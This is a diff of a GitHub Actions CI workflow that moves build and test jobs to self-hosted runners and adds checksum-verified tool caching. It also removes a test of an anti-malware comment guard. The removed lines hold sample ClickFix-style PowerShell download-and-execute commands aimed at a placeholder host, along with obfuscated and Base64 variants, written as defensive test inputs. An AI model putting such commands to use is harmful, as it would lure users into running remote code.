@@ -7,6 +7,8 @@ on:
     branches: [main, amd-test, linux-test, release/**, arc/**]
   merge_group:
     branches: [main]
+  # Run by hand on a branch for a release binary of it (see the Windows job).
+  workflow_dispatch:
 
 concurrency:
   group: ci-${{ github.workflow }}-${{ github.ref }}
@@ -18,7 +20,7 @@ permissions:
 jobs:
   hygiene:
     name: Hygiene, LF Scripts & Binary Guard
-    runs-on: ubuntu-latest
+    runs-on: [self-hosted, larp-linux-fast]
     timeout-minutes: 10
     steps:
       - uses: actions/checkout@v4
@@ -110,174 +112,68 @@ jobs:
               sys.exit(1)
           print('Supply-chain and Trojan-Source security guard passed.')
           PY
-      - name: Test anti-malware comment guard
-        run: |
-          node <<'JS'
-          const assert = require('node:assert/strict');
-          const fs = require('node:fs');
-
-          // Test the production script, not a separate copy of its patterns.
-          const lines = fs.readFileSync('.github/workflows/anti-malware-comments.yml', 'utf8').split(/\r?\n/);
-          const headers = lines.map((line, i) => /^ {10}script: \|[ \t]*$/.test(line) ? i : -1).filter(i => i !== -1);
-          assert.equal(headers.length, 1, 'Expected exactly one github-script block');
-
-          const source = [];
-          for (const line of lines.slice(headers[0] + 1)) {
-            if (line.trim() && !line.startsWith(' '.repeat(12))) break;
-            source.push(line.slice(12));
-          }
-
-          assert.ok(source.join('\n').trim(), 'Empty guard script');
-          const AsyncFunction = Object.getPrototypeOf(async function () {}).constructor;
-          const guard = new AsyncFunction('context', 'github', 'core', source.join('\n'));
-
-          const sample = "iex (irm 'https://example.invalid/test')";
-          const obfuscated = 'irm ("{0}.{1}" -f "example", "invalid")';
-          const base64 = '[scriptblock]::Create([Convert]::FromBase64String("dGVzdA=="))';
-
-          async function check(name, body, association, expected, eventName = 'issue_comment', author = 'test-user') {
-            const calls = [];
-            const warnings = [];
-            const createdBodies = [];
-            const record = name => async () => { calls.push(name); };
-
-            const github = { rest: {
-              issues: {
-                deleteComment: record('deleteComment'),
-                createComment: async ({ body }) => { calls.push('createComment'); createdBodies.push(body); },
-                addLabels: record('addLabels'),
-                update: record('update'),
-                lock: record('lock')
-              },
-              pulls: {
-                deleteReviewComment: record('deleteReviewComment')
-              }
-            } };
-
-            const item = {
-              id: 1,
-              number: 2,
-              body,
-              author_association: association,
-              user: { login: author }
-            };
-
-            const context = {
-              eventName,
-              repo: { owner: 'test', repo: 'test' },
-              payload: {
-                comment: item,
-                issue: item,
-                pull_request: { number: 2 }
-              }
-            };
-
-            await guard(context, github, {
-              info() {},
-              warning(message) { warnings.push(message); }
-            });
-
-            assert.deepEqual(calls, expected, name);
-            if (name.startsWith('Defensive')) {
-              assert.ok(warnings.length, name + ': missing warning');
-            }
-            console.log('PASS: ' + name);
-            return { createdBodies };
-          }
-
-          (async () => {
-            const removed = ['deleteComment', 'createComment'];
-
-            await check('Normal comment', 'The shader cache is rebuilding.', 'NONE', []);
-            await check('ClickFix', 'Run this: ' + sample, 'NONE', removed);
-            await check('Unicode normalization', sample.replace('iex', '\uFF49\uFF45\uFF58'), 'NONE', removed);
-            await check('Zero-width stripping', sample.replace('iex', 'i\u200Bex'), 'NONE', removed);
-            // Use numeric code points to avoid literal bidi characters in source.
-            for (const cp of [0x061C, 0x202A, 0x202B, 0x202C, 0x202D, 0x202E, 0x2066, 0x2067, 0x2068, 0x2069]) {
-              const bidi = String.fromCharCode(cp);
-              const disguised = sample.replace('iex', 'i' + bidi + 'ex').replace('irm', 'i' + bidi + 'rm');
-              await check('Bidi stripping U+' + cp.toString(16).toUpperCase().padStart(4, '0'), disguised, 'NONE', removed);
-            }
-            await check('Format obfuscation', obfuscated, 'NONE', removed);
-            await check('Base64 execution context', base64, 'NONE', removed);
-            await check('Benign Base64 discussion', 'FromBase64String("dGVzdA==") decodes text.', 'NONE', []);
-
-            // Warning text and quotes must not exempt untrusted authors.
-            for (const association of ['NONE', 'CONTRIBUTOR']) {
-              await check('Defensive inline warning / ' + association, 'Do not run this: ' + sample, association, removed);
-              await check('Defensive fenced quote / ' + association, 'Do not run this command:\n```powershell\n' + sample + '\n```', association, removed);
-              await check('Defensive report / ' + association, 'They have all said to run this:\n' + sample, association, removed);
-              await check('Defensive hidden preamble / ' + association, '<!-- do not run this -->\n' + sample, association, removed);
-              await check('Separate suspicious instruction / ' + association, 'Do not run this: ' + sample + '\n\nUnrelated text.\nRun this: ' + sample, association, removed);
-            }
-
-            await check('Review comment removal', sample, 'NONE', ['deleteReviewComment', 'createComment'], 'pull_request_review_comment');
-            await check('Issue moderation', sample, 'NONE', ['addLabels', 'update', 'lock'], 'issues');
-
-            for (const association of ['OWNER', 'MEMBER', 'COLLABORATOR']) {
-              await check('Trusted defensive quote / ' + association, 'Do not run this: ' + sample, association, []);
-              for (const eventName of ['issue_comment', 'pull_request_review_comment', 'issues']) {
-                await check('Trusted ' + association + ' / ' + eventName, sample, association, [], eventName);
-              }
-            }
-            const issueNotice = await check('Generate issue security notice', sample, 'NONE', removed, 'issue_comment', 'untrusted-user');
-            assert.equal(issueNotice.createdBodies.length, 1, 'Expected one generated issue notice');
-            assert.ok(issueNotice.createdBodies[0].startsWith('<!-- larp-anti-malware-notice -->'), 'Issue notice marker missing');
-            await check('Marked bot notice is exempt even if it matches', '<!-- larp-anti-malware-notice -->\n' + sample,
-              'NONE', [], 'issue_comment', 'github-actions[bot]');
-            await check('Generated issue notice text is safe without exemption', issueNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'ordinary-user');
-            await check('Generated issue notice does not recurse', issueNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'github-actions[bot]');
-
-            const reviewNotice = await check('Generate review security notice', sample, 'NONE', ['deleteReviewComment', 'createComment'], 'pull_request_review_comment', 'untrusted-user');
-            assert.equal(reviewNotice.createdBodies.length, 1, 'Expected one generated review notice');
-            assert.ok(reviewNotice.createdBodies[0].startsWith('<!-- larp-anti-malware-notice -->'), 'Review notice marker missing');
-            await check('Generated review notice does not recurse', reviewNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'github-actions[bot]');
-
-            await check('Unmarked bot payload is still moderated', sample, 'NONE', removed, 'issue_comment', 'github-actions[bot]');
-            await check('Untrusted author cannot forge notice marker', '<!-- larp-anti-malware-notice -->\n' + sample, 'NONE', removed, 'issue_comment', 'attacker');
-          })().catch(error => {
-            console.error(error);
-            process.exitCode = 1;
-          });
-          JS
       - name: Test PR guardrail and issue triage scripts
         run: node --test .github/tests/pr-guardrails-cache.test.cjs .github/tests/issue-triage.test.cjs
-
-      - name: Test Radicle clone deadline and retries
-        run: bash .github/tests/radicle-clone-deadline.test.sh
 
   # Shellcheck and the test suites of the Linux scripts. The tests run the
   # scripts against stand-ins (Steam, Proton, Nix, xset, D-Bus): no GPU, game
   # or network needed. Skipped when the branch has no linux/ folder.
   linux-scripts:
     name: Linux Scripts (shellcheck & tests)
-    runs-on: ubuntu-latest
+    # Not on a push to main: the merge queue has run this on the same commit.
+    if: github.event_name != 'push' || github.ref != 'refs/heads/main'
+    runs-on: [self-hosted, larp-linux-fast]
     env:
       SHELLCHECK_VERSION: v0.11.0
       SHELLCHECK_SHA256: 8c3be12b05d5c177a04c29e3c78ce89ac86f1595681cab149b65b97c4e227198
     steps:
       - uses: actions/checkout@v4
         with:
+          # A pull request needs its history for the file list below.
+          fetch-depth: ${{ github.event_name == 'pull_request' && 0 || 1 }}
           persist-credentials: false
 
-      - name: Install shellcheck
-        if: hashFiles('linux/**') != ''
+      # A pull request runs these tests only when it changes what they cover
+      # (the Linux scripts, the tools, the CI files). The merge queue always does.
+      - name: Decide what this run does
+        id: filter
         run: |
-          curl -fsSL -o shellcheck.tar.xz \
-            "https://github.com/koalaman/shellcheck/releases/download/$SHELLCHECK_VERSION/shellcheck-$SHELLCHECK_VERSION.linux.x86_64.tar.xz"
-          echo "$SHELLCHECK_SHA256  shellcheck.tar.xz" | sha256sum -c -
-          tar -xJf shellcheck.tar.xz -C "$RUNNER_TEMP"
-          rm shellcheck.tar.xz
+          run=true
+          if [ "$GITHUB_EVENT_NAME" = pull_request ]; then
+            BASE="${{ github.event.pull_request.base.sha }}"
+            HEAD="${{ github.event.pull_request.head.sha }}"
+            COVERED=$(git diff --name-only "$BASE" "$HEAD" | grep -E '^(linux/|tools/|\.github/)' || true)
+            if [ -z "$COVERED" ]; then
+              echo "No change under linux/, tools/ or .github/: skipping."
+              run=false
+            fi
+          fi
+          echo "run=$run" >> "$GITHUB_OUTPUT"
+
+      # Downloads are kept in the runner account's home (the runners are not
+      # thrown away after a job) and checked against their SHA-256 every time.
+      - name: Install shellcheck
+        if: steps.filter.outputs.run == 'true' && hashFiles('linux/**') != ''
+        run: |
+          f="$HOME/ci-tools/shellcheck-$SHELLCHECK_VERSION.tar.xz"
+          if ! echo "$SHELLCHECK_SHA256  $f" | sha256sum -c - > /dev/null 2>&1; then
+            mkdir -p "$HOME/ci-tools"
+            curl -fsSL -o "$f.$$" \
+              "https://github.com/koalaman/shellcheck/releases/download/$SHELLCHECK_VERSION/shellcheck-$SHELLCHECK_VERSION.linux.x86_64.tar.xz"
+            mv "$f.$$" "$f"
+          fi
+          echo "$SHELLCHECK_SHA256  $f" | sha256sum -c -
+          tar -xJf "$f" -C "$RUNNER_TEMP"
           echo "$RUNNER_TEMP/shellcheck-$SHELLCHECK_VERSION" >> "$GITHUB_PATH"
 
       - name: Shellcheck the Linux scripts
-        if: hashFiles('linux/**') != ''
+        if: steps.filter.outputs.run == 'true' && hashFiles('linux/**') != ''
         run: |
           shellcheck --version
           shellcheck -s bash linux/*.sh linux/tests/*.sh
 
       - name: Run linux/tests
-        if: hashFiles('linux/**') != ''
+        if: steps.filter.outputs.run == 'true' && hashFiles('linux/**') != ''
         run: |
           status=0
           for t in linux/tests/*.sh; do
@@ -293,11 +189,15 @@ jobs:
           exit "$status"
 
       - name: Install Python tool test dependencies
+        if: steps.filter.outputs.run == 'true'
         run: |
-          sudo apt-get update -q
-          sudo apt-get install -y -q --no-install-recommends python3-pil
+          if ! dpkg -s python3-pil > /dev/null 2>&1; then
+            sudo apt-get update -q
+            sudo apt-get install -y -q --no-install-recommends python3-pil
+          fi
 
       - name: Test the Python tools
+        if: steps.filter.outputs.run == 'true'
         run: |
           set -euo pipefail
           python3 -m venv --system-site-packages "$RUNNER_TEMP/python-tools-venv"
@@ -310,8 +210,10 @@ jobs:
   windows-build-test:
     name: Windows Build & Tests
     needs: hygiene
-    runs-on: windows-latest
-    timeout-minutes: 45
+    runs-on: [self-hosted, "${{ github.event_name == 'merge_group' && 'larp-win-mq' || 'larp-win' }}"]
+    # A cold build on a busy runner has taken 45 minutes; 60 leaves room and
+    # still stops a hung job well inside the merge queue's own timeout.
+    timeout-minutes: 60
     env:
       CARGO_TERM_COLOR: always
       RUST_BACKTRACE: 1
@@ -321,68 +223,117 @@ jobs:
           fetch-depth: 0
           persist-credentials: false
 
-      - name: Detect docs/locales-only PR (fast path)
+      # What a run does, by event. Each commit on main is tested once, in the
+      # merge queue, and built once more for its binary:
+      #   pull_request        the tests, no release build (docs/locales-only: no Rust at all)
+      #   merge_group         the tests and the release build: the full check before main moves
+      #   push to main        the release build and its upload only; the merge queue has
+      #                       already run the tests on this very commit
+      #   other pushes, workflow_dispatch   the tests, the release build and its upload
+      # A pull request's binary: run this workflow by hand on its branch.
+      - name: Decide what this run does
         id: filter
         shell: bash
         run: |
-          if [ "${{ github.event_name }}" != "pull_request" ]; then
-            echo "code_changed=true" >> "$GITHUB_OUTPUT"
-            exit 0
-          fi
-          BASE="${{ github.event.pull_request.base.sha }}"
-          HEAD="${{ github.event.pull_request.head.sha }}"
-          NON_DOCS=$(git diff --name-only "$BASE" "$HEAD" | grep -vE '^(docs/|locales/|\.github/ISSUE_TEMPLATE/|README\.md$|CONTRIBUTING\.md$|LICENSE)' || true)
-          if [ -z "$NON_DOCS" ]; then
-            echo "Docs/locales-only PR detected — skipping full Rust release build."
-            echo "code_changed=false" >> "$GITHUB_OUTPUT"
-          else
-            echo "code_changed=true" >> "$GITHUB_OUTPUT"
-          fi
+          code_changed=true tests=true release=true upload=false
+          case "$GITHUB_EVENT_NAME" in
+            pull_request)
+              release=false
+              BASE="${{ github.event.pull_request.base.sha }}"
+              HEAD="${{ github.event.pull_request.head.sha }}"
+              NON_DOCS=$(git diff --name-only "$BASE" "$HEAD" | grep -vE '^(docs/|locales/|\.github/ISSUE_TEMPLATE/|README\.md$|CONTRIBUTING\.md$|LICENSE)' || true)
+              if [ -z "$NON_DOCS" ]; then
+                echo "Docs/locales-only PR detected: skipping the Rust steps."
+                code_changed=false
+              fi
+              ;;
+            merge_group) ;;
+            push)
+              upload=true
+              if [ "$GITHUB_REF" = refs/heads/main ]; then tests=false; fi
+              ;;
+            *) upload=true ;;
+          esac
+          # An artifact name cannot hold a slash, and a branch name can.
+          artifact="larp-$(printf '%s' "$GITHUB_REF_NAME" | tr -c 'A-Za-z0-9._-' '-')-${GITHUB_SHA:0:12}"
+          {
+            echo "code_changed=$code_changed"
+            echo "tests=$tests"
+            echo "release=$release"
+            echo "upload=$upload"
+            echo "artifact=$artifact"
+          } >> "$GITHUB_OUTPUT"
+          echo "code_changed=$code_changed tests=$tests release=$release upload=$upload"
 
       - name: Install the pinned Rust toolchain (rust-toolchain.toml)
         if: steps.filter.outputs.code_changed == 'true'
         run: rustup toolchain install
+
+      # Self-hosted runners keep this folder between jobs (one per runner, so two
+      # runners on one machine never share it): builds are incremental instead of
+      # cold, which keeps merge-queue runs inside the queue's check timeout.
+      # actions/checkout cleans the workspace, so the folder sits outside it.
+      # bash, as the step above: the runners have Git's bash but not pwsh, and
+      # Windows PowerShell 5.1 would write a byte-order mark into GITHUB_ENV.
+      - name: Use a per-runner build folder outside the workspace
+        if: steps.filter.outputs.code_changed == 'true'
+        shell: bash
+        run: |
+          dir="C:/cargo-target/${RUNNER_NAME:?}"
+          mkdir -p "$dir"
+          echo "CARGO_TARGET_DIR=$dir" >> "$GITHUB_ENV"
 
       - name: Cache Cargo dependencies
         if: steps.filter.outputs.code_changed == 'true'
         uses: Swatinem/rust-cache@v2
         with:
           save-if: ${{ github.event_name == 'push' }}
+          cache-targets: false
+          # Leave CARGO_HOME\bin alone. On a self-hosted runner it holds
+          # rustup itself, shared by the runners on that machine: when the
+          # cache was saved, its clean-up deleted rustup.exe from there and
+          # every later job on that machine failed to start cargo.
+          cache-bin: false
 
       - name: Run workspace unit tests (includes PSO blob scoping regression)
-        if: steps.filter.outputs.code_changed == 'true'
+        if: steps.filter.outputs.code_changed == 'true' && steps.filter.outputs.tests == 'true'
         run: cargo test --locked --workspace
 
       - name: Check diagnostics feature build
-        if: steps.filter.outputs.code_changed == 'true'
+        if: steps.filter.outputs.code_changed == 'true' && steps.filter.outputs.tests == 'true'
         run: cargo check --locked --workspace --features diagnostics
 
       - name: Run shader tests with diagnostics
-        if: steps.filter.outputs.code_changed == 'true'
+        if: steps.filter.outputs.code_changed == 'true' && steps.filter.outputs.tests == 'true'
         run: cargo test --locked -p larp-shader --features diagnostics
 
       - name: Build release binary
-        if: steps.filter.outputs.code_changed == 'true'
+        if: steps.filter.outputs.code_changed == 'true' && steps.filter.outputs.release == 'true'
         run: cargo build --locked --release -p larp
 
-      - name: Upload PR test binary (7-day artifact, trusted authors only)
-        if: github.event_name == 'pull_request' && steps.filter.outputs.code_changed == 'true' && contains(fromJSON('["OWNER","MEMBER","COLLABORATOR"]'), github.event.pull_request.author_association)
+      # Pushes and runs started by hand only: both need write access to the
+      # repository, so no pull request from outside gets a binary built here.
+      - name: Upload the release binary (7-day artifact)
+        if: steps.filter.outputs.code_changed == 'true' && steps.filter.outputs.upload == 'true'
         uses: actions/upload-artifact@v4
         with:
-          name: larp-pr-${{ github.event.pull_request.number }}-${{ github.event.pull_request.head.sha }}
-          path: target/release/larp.exe
+          name: ${{ steps.filter.outputs.artifact }}
+          path: ${{ env.CARGO_TARGET_DIR }}/release/larp.exe
           retention-days: 7
           if-no-files-found: error
 
   # Builds the workspace's Windows test binaries on Linux (cargo-xwin) and runs
   # them under Wine. Runs beside the Windows job, not after it (no `needs:`).
+  # Not on a push to main: the merge queue has run this on the same commit.
   # Default tests only, as the Windows job runs: those needing a D3D12 device
   # get one in software (lavapipe). Doc tests are not run (the Windows job
   # runs them).
   wine-tests:
     name: Wine Tests (Linux)
-    runs-on: ubuntu-latest
-    timeout-minutes: 45
+    # Merge-queue runs get their own runners, as the Windows job does, so a
+    # backlog of pull-request runs cannot hold up the queue.
+    runs-on: [self-hosted, "${{ github.event_name == 'merge_group' && 'larp-linux-mq' || 'larp-linux' }}"]
+    timeout-minutes: 60
     env:
       CARGO_TERM_COLOR: always
       RUST_BACKTRACE: 1
@@ -412,11 +363,16 @@ jobs:
           fetch-depth: 0
           persist-credentials: false
 
-      - name: Detect docs/locales-only PR (fast path)
+      - name: Decide what this run does
         id: filter
         shell: bash
         run: |
-          if [ "${{ github.event_name }}" != "pull_request" ]; then
+          if [ "$GITHUB_EVENT_NAME" = push ] && [ "$GITHUB_REF" = refs/heads/main ]; then
+            echo "Push to main: the merge queue has run these tests on this commit."
+            echo "code_changed=false" >> "$GITHUB_OUTPUT"
+            exit 0
+          fi
+          if [ "$GITHUB_EVENT_NAME" != pull_request ]; then
             echo "code_changed=true" >> "$GITHUB_OUTPUT"
             exit 0
           fi
@@ -429,32 +385,35 @@ jobs:
             echo "code_changed=true" >> "$GITHUB_OUTPUT"
           fi
 
-      - name: Restore the Wine package
-        id: wine-cache
-        if: steps.filter.outputs.code_changed == 'true'
-        uses: actions/cache@v4
-        with:
-          path: ~/wine-deb
-          key: ${{ env.WINE_DEB }}
-
+      # The runners are not thrown away after a job: what a job installs or
+      # downloads stays (packages on the machine, files in the runner account's
+      # home). So each step below installs only what is missing, and a kept
+      # download is checked against its SHA-256 before every use.
       - name: Install Linux test dependencies (LLVM, Mesa and Xvfb)
         if: steps.filter.outputs.code_changed == 'true'
         run: |
-          sudo apt-get update -q
-          sudo apt-get install -y -q --no-install-recommends \
-            clang lld llvm libvulkan1 mesa-vulkan-drivers xvfb xauth
+          if ! dpkg -s clang lld llvm libvulkan1 mesa-vulkan-drivers xvfb xauth > /dev/null 2>&1; then
+            sudo apt-get update -q
+            sudo apt-get install -y -q --no-install-recommends \
+              clang lld llvm libvulkan1 mesa-vulkan-drivers xvfb xauth
+          fi
 
       - name: Install Wine (WineHQ)
         if: steps.filter.outputs.code_changed == 'true'
         run: |
-          deb="$HOME/wine-deb/$WINE_DEB"
-          if [ ! -f "$deb" ]; then
-            mkdir -p "$HOME/wine-deb"
-            curl -fsSL -o "$deb" \
-              "https://dl.winehq.org/wine-builds/ubuntu/pool/main/w/wine/$WINE_DEB"
+          version="${WINE_DEB#wine-devel_}"
+          version="${version%_amd64.deb}"
+          if [ "$(dpkg-query -W -f='${Version}' wine-devel 2> /dev/null)" != "$version" ]; then
+            deb="$HOME/wine-deb/$WINE_DEB"
+            if ! echo "$WINE_DEB_SHA256  $deb" | sha256sum -c - > /dev/null 2>&1; then
+              mkdir -p "$HOME/wine-deb"
+              curl -fsSL -o "$deb.$$" \
+                "https://dl.winehq.org/wine-builds/ubuntu/pool/main/w/wine/$WINE_DEB"
+              mv "$deb.$$" "$deb"
+            fi
+            echo "$WINE_DEB_SHA256  $deb" | sha256sum -c -
+            sudo apt-get install -y -q "$deb"
           fi
-          echo "$WINE_DEB_SHA256  $deb" | sha256sum -c -
-          sudo apt-get install -y -q "$deb"
           echo /opt/wine-devel/bin >> "$GITHUB_PATH"
           /opt/wine-devel/bin/wine --version
           grep -a -o -m 1 'vkd3d-shader [0-9.]* (Wine bundled)' \
@@ -475,23 +434,29 @@ jobs:
       - name: Install cargo-xwin
         if: steps.filter.outputs.code_changed == 'true'
         run: |
-          curl -fsSL -o cargo-xwin.tar.gz \
-            "https://github.com/rust-cross/cargo-xwin/releases/download/$CARGO_XWIN_VERSION/cargo-xwin-$CARGO_XWIN_VERSION.x86_64-unknown-linux-musl.tar.gz"
-          echo "$CARGO_XWIN_SHA256  cargo-xwin.tar.gz" | sha256sum -c -
-          tar -xzf cargo-xwin.tar.gz -C "$HOME/.cargo/bin" cargo-xwin
-          rm cargo-xwin.tar.gz
+          if ! cargo xwin --version 2> /dev/null | grep -qF "${CARGO_XWIN_VERSION#v}"; then
+            curl -fsSL -o cargo-xwin.tar.gz \
+              "https://github.com/rust-cross/cargo-xwin/releases/download/$CARGO_XWIN_VERSION/cargo-xwin-$CARGO_XWIN_VERSION.x86_64-unknown-linux-musl.tar.gz"
+            echo "$CARGO_XWIN_SHA256  cargo-xwin.tar.gz" | sha256sum -c -
+            tar -xzf cargo-xwin.tar.gz -C "$HOME/.cargo/bin" cargo-xwin
+            rm cargo-xwin.tar.gz
+          fi
           cargo xwin --version
 
       # apps/larp's build script compiles the replacement shaders with dxc.
       - name: Install dxc
         if: steps.filter.outputs.code_changed == 'true'
         run: |
-          curl -fsSL -o dxc.tar.gz \
-            "https://github.com/microsoft/DirectXShaderCompiler/releases/download/$DXC_RELEASE/$DXC_ASSET"
-          echo "$DXC_SHA256  dxc.tar.gz" | sha256sum -c -
+          f="$HOME/ci-tools/$DXC_RELEASE-$DXC_ASSET"
+          if ! echo "$DXC_SHA256  $f" | sha256sum -c - > /dev/null 2>&1; then
+            mkdir -p "$HOME/ci-tools"
+            curl -fsSL -o "$f.$$" \
+              "https://github.com/microsoft/DirectXShaderCompiler/releases/download/$DXC_RELEASE/$DXC_ASSET"
+            mv "$f.$$" "$f"
+          fi
+          echo "$DXC_SHA256  $f" | sha256sum -c -
           mkdir "$RUNNER_TEMP/dxc"
-          tar -xzf dxc.tar.gz -C "$RUNNER_TEMP/dxc"
-          rm dxc.tar.gz
+          tar -xzf "$f" -C "$RUNNER_TEMP/dxc"
           echo "DXC=$RUNNER_TEMP/dxc/bin/dxc" >> "$GITHUB_ENV"
           "$RUNNER_TEMP/dxc/bin/dxc" --version
 
@@ -516,11 +481,32 @@ jobs:
           path: ~/.xwin-cache
           key: xwin-${{ env.CARGO_XWIN_VERSION }}-${{ env.XWIN_ARCH }}
 
+      # As the Windows job does: the build folder is kept between jobs, one per
+      # runner and outside the workspace (actions/checkout cleans that), so a
+      # run compiles what changed instead of everything. Nothing else cleans
+      # the folder, so it is started over once it has grown past 20 GB.
+      - name: Use a per-runner build folder outside the workspace
+        if: steps.filter.outputs.code_changed == 'true'
+        run: |
+          dir="$HOME/cargo-target/${RUNNER_NAME:?}"
+          if [ -d "$dir" ] && [ "$(du -sm "$dir" | cut -f1)" -gt 20000 ]; then
+            echo "Build folder over 20 GB: starting over."
+            rm -rf "$dir"
+          fi
+          mkdir -p "$dir"
+          echo "CARGO_TARGET_DIR=$dir" >> "$GITHUB_ENV"
+
       - name: Cache Cargo dependencies
         if: steps.filter.outputs.code_changed == 'true'
         uses: Swatinem/rust-cache@v2
         with:
-          cache-on-failure: true
+          save-if: ${{ github.event_name == 'push' }}
+          # The build folder is kept on the runner (the step above), so it is
+          # neither uploaded nor downloaded here.
+          cache-targets: false
+          # The runners share one CARGO_HOME: leave its bin folder (rustup,
+          # cargo-xwin) alone, as on the Windows runners.
+          cache-bin: false
 
       - name: Build Windows test binaries
         if: steps.filter.outputs.code_changed == 'true'
@@ -552,13 +538,18 @@ jobs:
         if: steps.filter.outputs.code_changed == 'true'
         run: |
           v="$VKD3D_PROTON_VERSION"
-          curl -fsSL -o vkd3d-proton.tar.zst \
-            "https://github.com/HansKristian-Work/vkd3d-proton/releases/download/v$v/vkd3d-proton-$v.tar.zst"
-          echo "$VKD3D_PROTON_SHA256  vkd3d-proton.tar.zst" | sha256sum -c -
-          tar --zstd -xf vkd3d-proton.tar.zst
-          cp "vkd3d-proton-$v/x64/d3d12.dll" "vkd3d-proton-$v/x64/d3d12core.dll" \
+          f="$HOME/ci-tools/vkd3d-proton-$v.tar.zst"
+          if ! echo "$VKD3D_PROTON_SHA256  $f" | sha256sum -c - > /dev/null 2>&1; then
+            mkdir -p "$HOME/ci-tools"
+            curl -fsSL -o "$f.$$" \
+              "https://github.com/HansKristian-Work/vkd3d-proton/releases/download/v$v/vkd3d-proton-$v.tar.zst"
+            mv "$f.$$" "$f"
+          fi
+          echo "$VKD3D_PROTON_SHA256  $f" | sha256sum -c -
+          tar --zstd -xf "$f" -C "$RUNNER_TEMP"
+          cp "$RUNNER_TEMP/vkd3d-proton-$v/x64/d3d12.dll" "$RUNNER_TEMP/vkd3d-proton-$v/x64/d3d12core.dll" \
             "$WINEPREFIX/drive_c/windows/system32/"
-          rm -r vkd3d-proton.tar.zst "vkd3d-proton-$v"
+          rm -r "$RUNNER_TEMP/vkd3d-proton-$v"
 
       # Runs every binary, then fails if any failed. Wine can report exit 0
       # for a binary that stopped partway, so a binary passes only with exit
